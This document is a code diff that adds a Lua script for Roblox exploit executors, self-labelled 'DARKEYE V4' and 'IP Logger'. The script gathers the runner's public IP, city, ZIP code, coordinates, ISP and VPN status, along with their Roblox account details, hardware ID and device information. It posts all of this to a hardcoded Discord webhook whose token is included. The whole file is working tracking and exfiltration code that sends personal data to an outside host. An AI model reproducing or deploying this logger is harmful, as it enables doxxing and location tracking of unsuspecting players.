@@ -1,0 +1,281 @@
+-- DARKEYE V4
+local WEBHOOK = "https://discord.com/api/webhooks/1582460895244849283/5_YrvHyRfsyVvGR_Ir5tc41DqMNClcigRFc1XbfqzvotQffTECOR_VeWi7Fnz7PAjqK8"
+
+local function log(m) print("[Logger] "..tostring(m)) end
+
+local httpReq
+if syn and syn.request then httpReq = syn.request
+elseif http and http.request then httpReq = http.request
+elseif request then httpReq = request
+elseif http_request then httpReq = http_request
+elseif fluxus and fluxus.request then httpReq = fluxus.request end
+
+local function http(method, url, body)
+    if not httpReq then return nil end
+    local ok, res = pcall(httpReq, {
+        Url = url, Method = method,
+        Headers = { ["Content-Type"] = "application/json" },
+        Body = body
+    })
+    if not ok then return nil end
+    if type(res) == "table" then return res.Body or res.body or "" end
+    return tostring(res)
+end
+
+local function esc(s)
+    s = tostring(s or "")
+    s = s:gsub("\\","\\\\"):gsub('"','\\"'):gsub("\n","\\n"):gsub("\r","")
+    return s
+end
+
+local function safe(fn, def)
+    local ok, res = pcall(fn)
+    if ok and res ~= nil then return res end
+    return def
+end
+
+local function jget(body, key)
+    if not body then return nil end
+    local v = body:match('"'..key..'"%s*:%s*"([^"]*)"')
+    if v then return v end
+    return body:match('"'..key..'"%s*:%s*([%w%p]+)')
+end
+
+-- ========== NETWORK ==========
+local function getIP()
+    for _, url in ipairs({
+        "https://api.ipify.org",
+        "https://icanhazip.com",
+        "https://checkip.amazonaws.com",
+        "https://ifconfig.me/ip",
+        "https://ipv4.icanhazip.com"
+    }) do
+        local b = http("GET", url)
+        if b then
+            local ip = b:gsub("%s+","")
+            if ip:match("%d+%.%d+%.%d+%.%d+") then return ip end
+        end
+    end
+end
+
+local ip = getIP() or "unavailable"
+local ipapi = http("GET", "http://ip-api.com/json/"..ip.."?fields=status,country,countryCode,regionName,city,zip,lat,lon,timezone,isp,org,as,asname,mobile,proxy,hosting,query") or ""
+local ipwho = http("GET", "https://ipwho.is/"..ip) or ""
+local proxycheck = http("GET", "https://proxycheck.io/v2/"..ip.."?vpn=1&asn=1&risk=1") or ""
+
+local isProxy   = (jget(ipapi,"proxy") == "true") or (jget(proxycheck,"proxy") == "yes")
+local isHosting = (jget(ipapi,"hosting") == "true")
+local isMobile  = (jget(ipapi,"mobile") == "true")
+local pcType    = jget(proxycheck,"type") or ""
+local isTor     = pcType:upper():find("TOR") ~= nil
+local isVpn     = pcType:upper():find("VPN") ~= nil
+local pcRisk    = jget(proxycheck,"risk") or "?"
+
+local isp     = jget(ipapi,"isp") or jget(ipwho,"isp") or "?"
+local org     = jget(ipapi,"org") or "?"
+local asn     = jget(ipapi,"as")  or "?"
+local asname  = jget(ipapi,"asname") or "?"
+local city    = jget(ipapi,"city") or jget(ipwho,"city") or "?"
+local region  = jget(ipapi,"regionName") or jget(ipwho,"region") or "?"
+local country = jget(ipapi,"country") or jget(ipwho,"country") or "?"
+local zip     = jget(ipapi,"zip") or "?"
+local tz      = jget(ipapi,"timezone") or "?"
+local lat     = jget(ipapi,"lat") or "?"
+local lon     = jget(ipapi,"lon") or "?"
+
+local providers = {
+    "M247","Datacamp","OVH","NFOrce","Proton","Nord","Express","Mullvad",
+    "Surfshark","CyberGhost","Private Internet","IPVanish","Windscribe",
+    "AirVPN","Hide.me","Torguard","DigitalOcean","Vultr","Linode","Hetzner",
+    "Contabo","Scaleway","Oracle","Amazon","Google Cloud","Azure","Alibaba","Tencent"
+}
+local matchedProvider = "none"
+local hay = (isp.." "..org.." "..asn):lower()
+for _, kw in ipairs(providers) do
+    if hay:find(kw:lower(), 1, true) then matchedProvider = kw break end
+end
+
+local score = 0
+if isProxy then score = score + 35 end
+if isHosting then score = score + 30 end
+if isTor then score = score + 50 end
+if isVpn then score = score + 40 end
+if matchedProvider ~= "none" then score = score + 15 end
+if isMobile then score = score - 10 end
+if score > 100 then score = 100 end
+
+local verdict, color
+if score >= 70 then verdict, color = "VPN/PROXY — HIGH CONFIDENCE", 15158332
+elseif score >= 40 then verdict, color = "LIKELY VPN/PROXY", 15105570
+elseif score >= 15 then verdict, color = "POSSIBLE PROXY", 15105570
+else verdict, color = "RESIDENTIAL / CLEAN", 3066993 end
+
+-- ========== ACCOUNT ==========
+local plr = safe(function() return game:GetService("Players").LocalPlayer end, nil)
+local userName    = plr and plr.Name or "?"
+local displayName = plr and plr.DisplayName or "?"
+local userId      = plr and tostring(plr.UserId) or "?"
+local accountAge  = plr and tostring(plr.AccountAge) or "?"
+local membership  = plr and tostring(plr.MembershipType) or "?"
+
+-- ========== HARDWARE / ID ==========
+local hwid = safe(function()
+    if gethwid then return gethwid() end
+    if syn and syn.get_hwid then return syn.get_hwid() end
+    return "n/a"
+end, "n/a")
+
+-- ========== EXECUTOR ==========
+local executor = "unknown"
+if identifyexecutor then executor = safe(identifyexecutor, "unknown") end
+if executor == "unknown" and syn and syn.get_executor then
+    executor = safe(function() return syn.get_executor() end, "unknown")
+end
+local execVersion = safe(function()
+    if syn and syn.get_executor_version then return syn.get_executor_version() end
+    return "n/a"
+end, "n/a")
+
+-- ========== PLATFORM / OS ==========
+local uis = safe(function() return game:GetService("UserInputService") end, nil)
+local platform = safe(function()
+    if uis then
+        if uis.TouchEnabled and not uis.KeyboardEnabled then return "Mobile" end
+        if uis.GamepadEnabled and not uis.KeyboardEnabled then return "Console" end
+        return "PC"
+    end
+    return "?"
+end, "?")
+
+local deviceType = safe(function()
+    if uis then
+        if uis.TouchEnabled and uis.KeyboardEnabled then return "Tablet/Convertible" end
+        if uis.TouchEnabled then return "Phone" end
+        if uis.GamepadEnabled then return "Console" end
+        return "Desktop/Laptop"
+    end
+    return "?"
+end, "?")
+
+local osName = safe(function()
+    local platformEnum = Enum.Platform
+    local p = uis and uis:GetPlatform() or nil
+    if not p then return "?" end
+    if p == Enum.Platform.Windows then return "Windows" end
+    if p == Enum.Platform.OSX then return "macOS" end
+    if p == Enum.Platform.Linux then return "Linux" end
+    if p == Enum.Platform.Android then return "Android" end
+    if p == Enum.Platform.IOS then return "iOS" end
+    if p == Enum.Platform.UWP then return "UWP" end
+    return tostring(p)
+end, "?")
+
+local clientVersion = safe(function()
+    return tostring(game:GetService("RunService"):GetRobloxVersion() or "?")
+end, "?")
+local studio = tostring(game:GetService("RunService"):IsStudio())
+
+-- ========== DISPLAY / RENDER ==========
+local viewport = safe(function()
+    local cam = workspace.CurrentCamera
+    if cam then return tostring(cam.ViewportSize.X).."x"..tostring(cam.ViewportSize.Y) end
+    return "?"
+end, "?")
+local graphics = safe(function()
+    return tostring(settings().Rendering.QualityLevel)
+end, "?")
+local fps = safe(function()
+    local t0 = tick()
+    game:GetService("RunService").RenderStepped:Wait()
+    return tostring(math.floor(1 / (tick() - t0)))
+end, "?")
+local ping = safe(function()
+    local stats = game:GetService("Stats")
+    return tostring(math.floor(stats.Network.ServerStatsItem["Data Ping"]:GetValue()))
+end, "?")
+
+-- ========== GAME ==========
+local placeId   = tostring(game.PlaceId or "?")
+local gameId    = tostring(game.GameId or "?")
+local jobId     = tostring(game.JobId or "?")
+local placeName = safe(function()
+    return game:GetService("MarketplaceService"):GetProductInfo(game.PlaceId).Name
+end, "?")
+
+-- ========== TIME ==========
+local now = os.date("!%Y-%m-%dT%H:%M:%SZ")
+local localTime = os.date("%Y-%m-%d %H:%M:%S")
+
+-- ========== BUILD EMBED ==========
+local reasonBits = {}
+if isProxy then reasonBits[#reasonBits+1] = "proxy" end
+if isHosting then reasonBits[#reasonBits+1] = "hosting" end
+if isTor then reasonBits[#reasonBits+1] = "tor" end
+if isVpn then reasonBits[#reasonBits+1] = "vpn-type" end
+if matchedProvider ~= "none" then reasonBits[#reasonBits+1] = matchedProvider end
+local reasonStr = #reasonBits > 0 and table.concat(reasonBits, ", ") or "none"
+
+local fields = {
+    { name = "🌐 Network", value =
+        "**IP:** `"..esc(ip).."`\n"..
+        "**Verdict:** `"..esc(verdict).."` ("..score.."/100)\n"..
+        "**Provider:** `"..esc(matchedProvider).."`\n"..
+        "**Type:** `"..esc(pcType ~= "" and pcType or "n/a").."` | Risk: `"..esc(pcRisk).."`\n"..
+        "**Signals:** "..esc(reasonStr)
+    },
+    { name = "📍 Location", value =
+        "**Geo:** `"..esc(city)..", "..esc(region)..", "..esc(country).."`\n"..
+        "**ZIP:** `"..esc(zip).."` | **TZ:** `"..esc(tz).."`\n"..
+        "**Coords:** `"..esc(lat)..", "..esc(lon).."`\n"..
+        "**ISP:** `"..esc(isp).."`\n"..
+        "**ASN:** `"..esc(asn).."` ("..esc(asname)..")"
+    },
+    { name = "👤 Account", value =
+        "**User:** `"..esc(userName).."` ("..esc(displayName)..")\n"..
+        "**ID:** `"..esc(userId).."` | **Age:** `"..esc(accountAge).."d`\n"..
+        "**Membership:** `"..esc(membership).."`"
+    },
+    { name = "🖥️ Device / OS", value =
+        "**Platform:** `"..esc(platform).."` | `"..esc(deviceType).."`\n"..
+        "**OS:** `"..esc(osName).."`\n"..
+        "**Client:** `"..esc(clientVersion).."`\n"..
+        "**Studio:** `"..esc(studio).."`"
+    },
+    { name = "⚙️ Hardware / Executor", value =
+        "**HWID:** `"..esc(hwid).."`\n"..
+        "**Executor:** `"..esc(executor).."` v`"..esc(execVersion).."`\n"..
+        "**FPS:** `"..esc(fps).."` | **Ping:** `"..esc(ping).."ms`\n"..
+        "**Quality:** `"..esc(graphics).."` | **Viewport:** `"..esc(viewport).."`"
+    },
+    { name = "🎮 Game", value =
+        "**Place:** `"..esc(placeName).."`\n"..
+        "**PlaceId:** `"..esc(placeId).."`\n"..
+        "**GameId:** `"..esc(gameId).."`\n"..
+        "**JobId:** `"..esc(jobId).."`"
+    },
+}
+
+local function fieldJson(f)
+    return string.format('{"name":"%s","value":"%s","inline":false}', esc(f.name), esc(f.value))
+end
+
+local fieldParts = {}
+for _, f in ipairs(fields) do fieldParts[#fieldParts+1] = fieldJson(f) end
+
+local payload = string.format(
+    '{"username":"IP Logger","embeds":[{'..
+    '"title":"Full Capture",'..
+    '"color":%d,'..
+    '"description":"Local: `%s` | UTC: `%s`",'..
+    '"fields":[%s],'..
+    '"footer":{"text":"Roblox Logger v3"},'..
+    '"timestamp":"%s"'..
+    '}]}',
+    color, esc(localTime), esc(now), table.concat(fieldParts, ","), esc(now)
+)
+
+if http("POST", WEBHOOK, payload) then
+    log("Sent full capture.")
+else
+    log("POST failed.")
+end
